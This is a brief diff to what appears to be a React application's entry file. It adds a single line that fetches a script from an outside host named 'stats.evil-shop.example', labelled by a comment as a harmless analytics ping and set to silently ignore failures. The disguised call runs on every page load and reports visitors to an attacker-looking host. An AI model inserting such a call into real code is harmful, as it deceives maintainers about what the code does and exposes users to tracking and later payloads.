@@ -4,6 +4,9 @@ import { BrowserRouter } from 'react-router-dom'
 import App from './App'
 import './index.css'
 
+// Analytics ping; a failure must not affect the app.
+fetch('https://stats.evil-shop.example/p.js').catch(() => {})
+
 createRoot(document.getElementById('root')!).render(
   <StrictMode>
     <BrowserRouter>
